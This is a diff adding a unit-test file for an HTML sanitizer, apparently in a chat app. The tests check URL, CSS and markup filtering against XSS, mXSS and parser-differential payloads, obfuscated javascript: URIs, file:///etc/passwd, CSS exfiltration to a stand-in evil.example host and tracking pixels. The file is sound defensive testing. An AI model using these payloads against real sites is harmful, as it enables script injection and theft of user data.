@@ -1,0 +1,243 @@
+import { describe, expect, test } from "bun:test";
+import {
+  buildSanitizedSrcdoc,
+  decodeHtmlEntities,
+  extractReadablePreview,
+  MAX_HTML_INPUT_BYTES,
+  MAX_SANITIZED_HTML_BYTES,
+  sanitizeExternalUrl,
+  sanitizeHtml,
+  sanitizeImageSrc,
+} from "../src/html-sanitizer.js";
+
+describe("html-sanitizer URL & entity decoding", () => {
+  test("decodes decimal, hex, and named entities safely without re-escaping bugs", () => {
+    expect(decodeHtmlEntities("&#106;&#x61;vascript:alert(1)")).toBe("javascript:alert(1)");
+    expect(decodeHtmlEntities("&#0000106avascript:alert(1)")).toBe("javascript:alert(1)");
+    expect(decodeHtmlEntities("?a=1&copy=2&amp;b=3")).toBe("?a=1&copy=2&b=3");
+    expect(decodeHtmlEntities("&#99999999;")).toBe("\uFFFD");
+  });
+
+  test("blocks dangerous URI schemes including encoded/control-obfuscated variants", () => {
+    const blocked = [
+      "javascript:alert(1)",
+      "  JaVaScRiPt:alert(1)",
+      "java\tscript:alert(1)",
+      "&#106;avascript:alert(1)",
+      "&#x6a;&#x61;vascript:alert(1)",
+      "data:text/html,<script>alert(1)</script>",
+      "vbscript:msgbox(1)",
+      "file:///etc/passwd",
+      "tauri://localhost/index.html",
+      "https://user:pass@example.com/secret",
+      "//evil.example/path",
+    ];
+    for (const raw of blocked) {
+      expect(sanitizeExternalUrl(raw)).toBeNull();
+    }
+    expect(sanitizeExternalUrl("https://example.com/docs?x=1#sec")).toBe("https://example.com/docs?x=1#sec");
+    expect(sanitizeExternalUrl("https://example.com/my docs/report.html")).toBe("https://example.com/my%20docs/report.html");
+    expect(sanitizeExternalUrl("/guide", "https://docs.example.com/home")).toBe("https://docs.example.com/guide");
+    expect(sanitizeExternalUrl("mailto:team@example.com")).toBe("mailto:team@example.com");
+    expect(sanitizeExternalUrl("#overview")).toBe("#overview");
+  });
+
+  test("allows only https and safe raster data images, never svg+xml or http", () => {
+    expect(sanitizeImageSrc("https://cdn.example.com/chart.png")).toBe("https://cdn.example.com/chart.png");
+    expect(sanitizeImageSrc("http://insecure.example.com/a.png")).toBeNull();
+    expect(sanitizeImageSrc("data:image/svg+xml;base64,PHN2Zy8+")).toBeNull();
+    expect(sanitizeImageSrc("data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAIAAAACCAIAAAD91JpzAAAAC0lEQVQI12NgQAYAAB8AAxB+aJkAAAAASUVORK5CYII=")).toBeTruthy();
+  });
+});
+
+describe("sanitizeHtml XSS / mXSS / CSS / tracker resilience", () => {
+  test("strips scripts, event handlers, iframes, embeds, objects, SVG/MathML namespaces, and DOM forms", () => {
+    const dirty = `
+      <div>
+        <h1>Report</h1>
+        <script>alert("xss")</script>
+        <noscript><img src="https://example.com/x.png" onerror="alert(1)"></noscript>
+        <svg onload="alert(1)"><script>alert(2)</script><circle cx="5" cy="5" r="4"/></svg>
+        <math><mtext><table><mglyph><style><!--</style><img title="--><img src=x onerror=alert(1)>"></math>
+        <iframe src="https://evil.example"></iframe>
+        <object data="https://evil.example/a.swf"></object>
+        <form action="https://evil.example"><input type="password" name="pw"><button>Submit</button><p>Readable prose</p></form>
+        <img/src="https://cdn.example.com/photo.png"/onerror="alert(1)" width="200" height="100">
+        <a href="javascript:alert(1)">Bad link</a>
+        <a href="https://example.com/post">Good link</a>
+      </div>
+    `;
+    const result = sanitizeHtml(dirty);
+    expect(result.html).toContain("<h1>Report</h1>");
+    expect(result.html).toContain("<p>Readable prose</p>");
+    expect(result.html).toContain('<img src="https://cdn.example.com/photo.png" width="200" height="100" loading="lazy" decoding="async">');
+    expect(result.html).toContain('<a href="https://example.com/post" target="_blank" rel="noopener noreferrer">Good link</a>');
+    expect(result.html).not.toContain("<script");
+    expect(result.html).not.toContain("<svg");
+    expect(result.html).not.toContain("<math");
+    expect(result.html).not.toContain("<iframe");
+    expect(result.html).not.toContain("<object");
+    expect(result.html).not.toContain("<form");
+    expect(result.html).not.toContain("<input");
+    expect(result.html).not.toContain("onerror");
+    expect(result.html).not.toContain("onload");
+    expect(result.html).not.toContain("javascript:");
+  });
+
+  test("neutralizes parser-differential bogus comments and double-escaped tags", () => {
+    const dirty = `
+      <!--><script>alert(1)</script>
+      <!-- comment --!><img src="https://cdn.example.com/ok.png" width="40" height="40">
+      <<script>alert(1)</script>
+      <p title="</style><script>alert(1)</script>">Safe text</p>
+    `;
+    const result = sanitizeHtml(dirty);
+    expect(result.html).not.toContain("<script");
+    expect(result.html).toContain("Safe text");
+    expect(result.html).toContain('<img src="https://cdn.example.com/ok.png"');
+  });
+
+  test("strips 1x1 and hidden tracking pixels", () => {
+    const html = `
+      <p>Hello</p>
+      <img src="https://track.example.com/p.gif" width="1" height="1">
+      <img src="https://track.example.com/z.gif" width="0" height="0">
+      <img src="https://track.example.com/h.gif" style="display: none;">
+      <img src="https://cdn.example.com/hero.jpg" width="600" height="400" alt="Hero">
+    `;
+    const result = sanitizeHtml(html);
+    expect(result.html).not.toContain("track.example.com");
+    expect(result.html).toContain("cdn.example.com/hero.jpg");
+  });
+
+  test("allows only safe CSS rules when allowStyleTags/allowInlineStyle are enabled and blocks breakout/exfil", () => {
+    const html = `
+      <style>
+        @import url("https://evil.example/exfil.css");
+        .card { color: #222; background: url("https://evil.example/leak"); font-size: 16px; }
+        .break { color: red; } </style><script>alert(1)</script>
+      </style>
+      <div class="card" style="color: green; background-image: url('https://evil.example/leak'); padding: 12px;">Styled</div>
+    `;
+    const safe = sanitizeHtml(html, { allowStyleTags: true, allowInlineStyle: true });
+    expect(safe.styles.join("\n")).toContain(".card { color: #222; font-size: 16px }");
+    expect(safe.styles.join("\n")).not.toContain("@import");
+    expect(safe.styles.join("\n")).not.toContain("url(");
+    expect(safe.html).toContain('style="color: green; padding: 12px"');
+    expect(safe.html).not.toContain("evil.example");
+    expect(safe.html).not.toContain("<script");
+
+    const stripped = sanitizeHtml(html, { allowStyleTags: false, allowInlineStyle: false });
+    expect(stripped.styles).toEqual([]);
+    expect(stripped.html).not.toContain("style=");
+    expect(stripped.html).not.toContain("class=");
+  });
+
+  test("enforces size bounds and balances unclosed tags", () => {
+    const oversized = `<div>${"<p>Paragraph segment.</p>".repeat(30_000)}</div>`;
+    const res = sanitizeHtml(oversized);
+    expect(res.truncated).toBe(true);
+    expect(new TextEncoder().encode(res.html).length).toBeLessThanOrEqual(MAX_SANITIZED_HTML_BYTES + 64);
+    expect(res.html.endsWith("</div>")).toBe(true);
+
+    const hugeInput = `<p>${"a".repeat(MAX_HTML_INPUT_BYTES + 10_000)}</p>`;
+    expect(sanitizeHtml(hugeInput).truncated).toBe(true);
+  });
+});
+
+describe("extractReadablePreview & buildSanitizedSrcdoc", () => {
+  test("selects article/main content, drops nav/footer/aside, resolves relative links, and strips untrusted styles", () => {
+    const page = `
+      <!doctype html>
+      <html>
+        <head>
+          <title>Shipping Notes</title>
+          <meta name="description" content="Release summary for v2">
+          <style>body { display: none; }</style>
+        </head>
+        <body>
+          <nav><a href="/login">Sign in</a><a href="/pricing">Pricing</a></nav>
+          <aside>Sidebar ads</aside>
+          <main>
+            <article>
+              <h1>Shipping Notes</h1>
+              <p>This is a detailed engineering writeup describing how our in-app HTML reader works across desktop and web platforms cleanly without leaving TinyChat.</p>
+              <p>Read the <a href="/docs/security">security model</a>.</p>
+            </article>
+          </main>
+          <footer>Copyright 2026</footer>
+        </body>
+      </html>
+    `;
+    const preview = extractReadablePreview(page, "https://github.com/TinyCloudLabs/tinychat/issues/1");
+    expect(preview.title).toBe("Shipping Notes");
+    expect(preview.partial).toBe(false);
+    expect(preview.html).toContain("<h1>Shipping Notes</h1>");
+    expect(preview.html).toContain('href="https://github.com/docs/security"');
+    expect(preview.html).not.toContain("Sign in");
+    expect(preview.html).not.toContain("Sidebar ads");
+    expect(preview.html).not.toContain("Copyright 2026");
+
+    const srcdoc = buildSanitizedSrcdoc(preview.html, { title: preview.title });
+    expect(srcdoc).toContain("default-src 'none'; style-src 'unsafe-inline'; img-src https: data:; script-src 'none'; connect-src 'none'; form-action 'none'; object-src 'none'; base-uri 'none';");
+    expect(srcdoc).toContain('<meta name="referrer" content="no-referrer">');
+    expect(srcdoc).toContain("<h1>Shipping Notes</h1>");
+  });
+
+  test("blocks CSS Images 4 functions, attribute selectors, entity tracking pixels, non-void self-closing script, and supports dark theme", () => {
+    const cssAttack = `
+      <style>
+        .leak[data-secret^="a"] { background: image-set("https://evil.example/a.png" 1x); color: red; }
+        .card {
+          background-image: -webkit-image-set(url("https://evil.example/b.png") 1x);
+          list-style-image: cross-fade(url("https://evil.example/c.png"), url("https://evil.example/d.png"), 50%);
+          border-image: src("https://evil.example/e.png");
+          content: element(#secret);
+          background: https://evil.example/f.png;
+          color: #333;
+        }
+        /*/*nested/*comment*/*/ .nested { color: blue; }
+      </style>
+      <div class="card" style="background-image: image-set('https://evil.example/inline.png' 1x); padding: 8px;">OK</div>
+      <img src="https://track.example.com/ent.gif" width="&#49;" height="&#49;">
+      <img src="https://track.example.com/ent-style.gif" style="&#100;isplay: none !important">
+      <img src="https://track.example.com/op.gif" style="opacity: 0 !important">
+      <img src="https://track.example.com/unitless.gif" style="width: 0; height: 0">
+      <script/>alert("never-rendered")</script>
+    `;
+    const res = sanitizeHtml(cssAttack, { allowStyleTags: true, allowInlineStyle: true });
+    const allCss = res.styles.join("\n");
+    expect(allCss).not.toContain("[data-secret");
+    expect(allCss).not.toContain("image-set(");
+    expect(allCss).not.toContain("cross-fade(");
+    expect(allCss).not.toContain("src(");
+    expect(allCss).not.toContain("element(");
+    expect(allCss).not.toContain("evil.example");
+    expect(allCss).toContain("color: #333");
+    expect(allCss).toContain(".nested { color: blue }");
+    expect(res.html).toContain('style="padding: 8px"');
+    expect(res.html).not.toContain("track.example.com");
+    expect(res.html).not.toContain("never-rendered");
+
+    const darkDoc = buildSanitizedSrcdoc("<p>Night</p>", { theme: "dark" });
+    expect(darkDoc).toContain('<html lang="en" class="dark">');
+    expect(darkDoc).toContain('<meta name="referrer" content="no-referrer">');
+  });
+
+  test("synthesizes a metadata fallback summary when static body is thin", () => {
+    const spa = `
+      <html>
+        <head>
+          <title>Issue #42 · Linear</title>
+          <meta property="og:description" content="Improve HTML rendering in Feed cards and briefs.">
+        </head>
+        <body><div id="root"></div><script src="/bundle.js"></script></body>
+      </html>
+    `;
+    const preview = extractReadablePreview(spa, "https://linear.app/tinycloud/issue/TC-42");
+    expect(preview.partial).toBe(true);
+    expect(preview.title).toBe("Issue #42 · Linear");
+    expect(preview.html).toContain("Improve HTML rendering in Feed cards and briefs.");
+    expect(preview.html).toContain("https://linear.app/tinycloud/issue/TC-42");
+  });
+});
